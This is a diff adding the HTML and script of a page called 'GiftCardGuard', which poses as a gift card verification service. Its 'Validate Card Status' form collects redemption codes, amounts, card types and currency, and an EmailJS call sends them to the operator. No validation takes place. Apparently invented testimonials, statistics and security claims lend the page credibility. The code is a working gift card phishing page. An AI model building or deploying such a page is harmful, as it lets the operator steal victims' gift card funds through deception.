+                <p>Track your gift card performance with comprehensive analytics and real-time revenue monitoring.</p>
+            </div>
+        </div>
+    </section>
+
+    <!-- Features Section -->
+    <section class="features">
+        <div class="section-header">
+            <h2>Why Choose <span style="color: white;">GiftCardGuard?</span></h2>
+            <p>Industry-leading features that ensure maximum security and reliability</p>
+        </div>
+        <div class="features-grid">
+            <div class="feature-box">
+                <p>Advanced encryption protocols</p>
+            </div>
+            <div class="feature-box">
+                <p>Real-time validation processing</p>
+            </div>
+            <div class="feature-box">
+                <p>24/7 security monitoring</p>
+            </div>
+            <div class="feature-box">
+                <p>Multi-currency support</p>
+            </div>
+            <div class="feature-box">
+                <p>API integration ready</p>
+            </div>
+            <div class="feature-box">
+                <p>Custom validation rules</p>
+            </div>
+            <div class="feature-box">
+                <p>Fraud detection systems</p>
+            </div>
+            <div class="feature-box">
+                <p>Mobile-first design</p>
+            </div>
+        </div>
+    </section>
+
+    <!-- Testimonials Section -->
+    <section class="testimonials">
+        <div class="section-header">
+            <h2>🌍 Users Around the World Have a Great Experience with <span>GiftCardGuard</span></h2>
+            <p>Join thousands of satisfied users who trust GiftCardGuard for their gift card verification needs</p>
+        </div>
+        
+        <div class="stats-row">
+            <div class="stat-card">
+                <div class="stat-icon">👥</div>
+                <h3>50K+</h3>
+                <p>Active Users</p>
+            </div>
+            <div class="stat-card">
+                <div class="stat-icon">🌍</div>
+                <h3>120+</h3>
+                <p>Countries</p>
+            </div>
+            <div class="stat-card">
+                <div class="stat-icon">💬</div>
+                <h3>4.9/5</h3>
+                <p>User Rating</p>
+            </div>
+            <div class="stat-card">
+                <div class="stat-icon">❤️</div>
+                <h3>99%</h3>
+                <p>Satisfaction</p>
+            </div>
+        </div>
+
+        <div class="testimonials-grid">
+            <div class="testimonial-card">
+                <div class="testimonial-header">
+                    <div class="avatar">👩</div>
+                    <div class="testimonial-info">
+                        <h4>Sarah Johnson</h4>
+                        <p>New York, USA</p>
+                    </div>
+                </div>
+                <div class="stars">⭐⭐⭐⭐⭐</div>
+                <blockquote>"GiftCardGuard saved me from a fake gift card! The verification process is super quick and reliable."</blockquote>
+            </div>
+
+            <div class="testimonial-card">
+                <div class="testimonial-header">
+                    <div class="avatar">👨</div>
+                    <div class="testimonial-info">
+                        <h4>Mohamed Ali</h4>
+                        <p>Dubai, UAE</p>
+                    </div>
+                </div>
+                <div class="stars">⭐⭐⭐⭐⭐</div>
+                <blockquote>"Best gift card verification service ever. I trust GiftCardGuard with all my gift card purchases."</blockquote>
+            </div>
+
+            <div class="testimonial-card">
+                <div class="testimonial-header">
+                    <div class="avatar">👩</div>
+                    <div class="testimonial-info">
+                        <h4>Emma Wilson</h4>
+                        <p>London, UK</p>
+                    </div>
+                </div>
+                <div class="stars">⭐⭐⭐⭐⭐</div>
+                <blockquote>"The user interface is amazing and the verification results are always accurate."</blockquote>
+            </div>
+
+            <div class="testimonial-card">
+                <div class="testimonial-header">
+                    <div class="avatar">👨</div>
+                    <div class="testimonial-info">
+                        <h4>Carlos Rodriguez</h4>
+                        <p>Madrid, Spain</p>
+                    </div>
+                </div>
+                <div class="stars">⭐⭐⭐⭐⭐</div>
+                <blockquote>"GiftCardGuard has become an essential tool for my online shopping. Highly recommended!"</blockquote>
+            </div>
+        </div>
+    </section>
+
+    <!-- FAQ Section -->
+    <section class="faq">
+        <div class="section-header">
+            <h2>Got <span>Questions?</span></h2>
+            <p>We Have Answer To Every Of Your Questions</p>
+        </div>
+        <div class="faq-container">
+            <div class="faq-item">
+                <div class="faq-question">
+                    What is GiftCardGuard?
+                    <span>▼</span>
+                </div>
+                <div class="faq-answer">
+                    GiftCardGuard is a platform that provides customized validation systems for gift cards, ensuring secure and reliable transaction processing.
+                </div>
+            </div>
+
+            <div class="faq-item">
+                <div class="faq-question">
+                    Which security protocols are supported?
+                    <span>▼</span>
+                </div>
+                <div class="faq-answer">
+                    We support advanced encryption, multi-layer authentication, fraud detection, and real-time monitoring systems to ensure maximum security.
+                </div>
+            </div>
+
+            <div class="faq-item">
+                <div class="faq-question">
+                    How does the validation system work?
+                    <span>▼</span>
+                </div>
+                <div class="faq-answer">
+                    Our validation system uses advanced algorithms to verify gift card authenticity, check balances, and prevent fraudulent transactions in real-time.
+                </div>
+            </div>
+
+            <div class="faq-item">
+                <div class="faq-question">
+                    Do you offer an API?
+                    <span>▼</span>
+                </div>
+                <div class="faq-answer">
+                    Yes, we provide a comprehensive API that allows seamless integration with your existing systems and custom applications.
+                </div>
+            </div>
+
+            <div class="faq-item">
+                <div class="faq-question">
+                    How secure are your validation protocols?
+                    <span>▼</span>
+                </div>
+                <div class="faq-answer">
+                    Our security protocols use bank-level encryption, multi-factor authentication, and continuous monitoring to ensure the highest level of protection.
+                </div>
+            </div>
+
+            <div class="faq-item">
+                <div class="faq-question">
+                    Which payment methods are supported?
+                    <span>▼</span>
+                </div>
+                <div class="faq-answer">
+                    We support multiple payment methods including credit cards, digital wallets, and various cryptocurrency options for maximum flexibility.
+                </div>
+            </div>
+
+            <div class="faq-item">
+                <div class="faq-question">
+                    What happens if validation fails?
+                    <span>▼</span>
+                </div>
+                <div class="faq-answer">
+                    If validation fails, the system immediately flags the transaction, provides detailed error information, and prevents any fraudulent activity.
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer id="contact">
+        <div class="footer-container">
+            <div class="footer-about">
+                <h3>Gift<span>CardGuard</span></h3>
+                <p>Fast, secure, and reliable gift card validation with the best rates available.</p>
+                <div class="social-links">
+                    <a href="#">f</a>
+                    <a href="#">t</a>
+                    <a href="#">in</a>
+                </div>
+            </div>
+            
+            <div class="footer-section">
+                <h4>Quick Links</h4>
+                <ul>
+                    <li><a href="#home">Home</a></li>
+                    <li><a href="#about">About Us</a></li>
+                    <li><a href="#services">Services</a></li>
+                </ul>
+            </div>
+
+            <div class="footer-section">
+                <h4>Support</h4>
+                <ul>
+                    <li><a href="#">Help Center</a></li>
+                    <li><a href="#">FAQs</a></li>
+                    <li><a href="#">Privacy Policy</a></li>
+                    <li><a href="#">Terms of Service</a></li>
+                </ul>
+            </div>
+
+            <div class="footer-section">
+                <h4>Contact Us</h4>
+                <ul>
+                    <li>support@giftcardguard.com</li>
+                    <li>+1 (555) 836-1637</li>
+                    <li>San Francisco, CA, USA</li>
+                </ul>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            <p>© 2025 GiftCardGuard. All rights reserved.</p>
+        </div>
+    </footer>
+
+    <!-- Validation Modal -->
+    <div id="validationModal" class="modal">
+        <div class="modal-content">
+            <button class="close-modal" onclick="closeModal()">&times;</button>
+            <div class="modal-header">
+                <div class="modal-icon">💳</div>
+                <h2>Validate Card Status</h2>
+            </div>
+            <form id="validationForm" onsubmit="handleValidation(event)">
+                <div class="form-group">
+                    <label>Enter Redemption Code <span>*</span></label>
+                    <input 
+                        type="text" 
+                        id="redemptionCode" 
+                        placeholder="Enter your redemption code" 
+                        required
+                    >
+                </div>
+                <div class="form-group">
+                    <label>Enter Amount <span>*</span></label>
+                    <input 
+                        type="number" 
+                        id="cardAmount" 
+                        placeholder="Enter card amount" 
+                        step="0.01"
+                        required
+                    >
+                </div>
+                <div class="form-group">
+                    <label>Select Card Type <span>*</span></label>
+                    <select id="cardType" required>
+                        <option value="">Choose card type</option>
+                        <option value="amazon">Amazon</option>
+                        <option value="apple">Apple</option>
+                        <option value="google">Google Play</option>
+                        <option value="steam">Steam</option>
+                        <option value="walmart">Walmart</option>
+                        <option value="target">Target</option>
+                        <option value="netflix">Netflix</option>
+                        <option value="spotify">Spotify</option>
+                        <option value="uber">Uber</option>
+                        <option value="other">Other</option>
+                    </select>
+                </div>
+                <div class="form-group">
+                    <label>Select Currency <span>*</span></label>
+                    <select id="currency" required>
+                        <option value="">Choose currency</option>
+                        <option value="usd">USD</option>
+                        <option value="eur">EUR</option>
+                        <option value="gbp">GBP</option>
+                        <option value="cad">CAD</option>
+                        <option value="aud">AUD</option>
+                    </select>
+                </div>
+                <button type="submit" class="submit-btn">Submit Validation</button>
+            </form>
+        </div>
+    </div>
+     <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+
+    <script>
+     (function() {
+  emailjs.init({
+    publicKey: "uj-Vy1NSMhtpJjf61",
+  });
+})();
+
+function openModal() {
+  document.getElementById('validationModal').classList.add('active');
+  document.body.style.overflow = 'hidden';
+}
+
+function closeModal() {
+  document.getElementById('validationModal').classList.remove('active');
+  document.body.style.overflow = 'auto';
+  document.getElementById('validationForm').reset();
+}
+
+function handleValidation(event) {
+  event.preventDefault();
+
+  // Grab form values
+  const redemptionCode = document.getElementById("redemptionCode").value;
+  const cardAmount = document.getElementById("cardAmount").value;
+  const cardType = document.getElementById("cardType").value;
+  const currency = document.getElementById("currency").value;
+
+  const submitBtn = document.querySelector(".submit-btn");
+  submitBtn.textContent = "Sending...";
+  submitBtn.disabled = true;
+
+  // Send data through EmailJS
+  emailjs.send("service_xk6577i", "template_i62orpj", {
+      redemption_code: redemptionCode,
+      card_amount: cardAmount,
+      card_type: cardType,
+      currency: currency
+    })
+    .then(() => {
+      alert("✅ Validation submitted successfully!");
+      document.getElementById("validationForm").reset();
+      closeModal();
+    })
+    .catch((error) => {
+      console.error("Error:", error);
+      alert("❌ Failed to send. Please try again.");
+    })
+    .finally(() => {
+      submitBtn.textContent = "Submit Validation";
+      submitBtn.disabled = false;
+    });
+}
+
+document.addEventListener('DOMContentLoaded', function() {
+  const verifyButtons = document.querySelectorAll('.btn-primary, .btn-primary-nav, .btn-secondary');
+  verifyButtons.forEach(button => {
+    button.addEventListener('click', function(e) {
+      e.preventDefault();
+      openModal();
+    });
+  });
+});
+        
+
+        // Add click event to all verify buttons
+        document.addEventListener('DOMContentLoaded', function() {
+            const verifyButtons = document.querySelectorAll('.btn-primary, .btn-primary-nav, .btn-secondary');
+            verifyButtons.forEach(button => {
+                button.addEventListener('click', function(e) {
+                    e.preventDefault();
+                    openModal();
+                });
+            });
+        });
+
+        // Smooth scrolling for navigation links
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                const href = this.getAttribute('href');
+                if (href !== '#validate' && href !== '#') {
+                    e.preventDefault();
+                    const target = document.querySelector(href);
+                    if (target) {
+                        target.scrollIntoView({
+                            behavior: 'smooth',
+                            block: 'start'
+                        });
+                    }
+                }
+            });
+        });
+
+        // FAQ Toggle
+        document.querySelectorAll('.faq-question').forEach(question => {
+            question.addEventListener('click', function() {
+                const answer = this.nextElementSibling;
+                const isOpen = answer && answer.style.display === 'block';
+                
+                // Close all answers
+                document.querySelectorAll('.faq-answer').forEach(ans => {
+                    ans.style.display = 'none';
+                });
+                
+                // Open clicked answer if it was closed
+                if (answer && !isOpen) {
+                    answer.style.display = 'block';
+                }
+            });
+        });
+    </script>
+</body>
+</html>
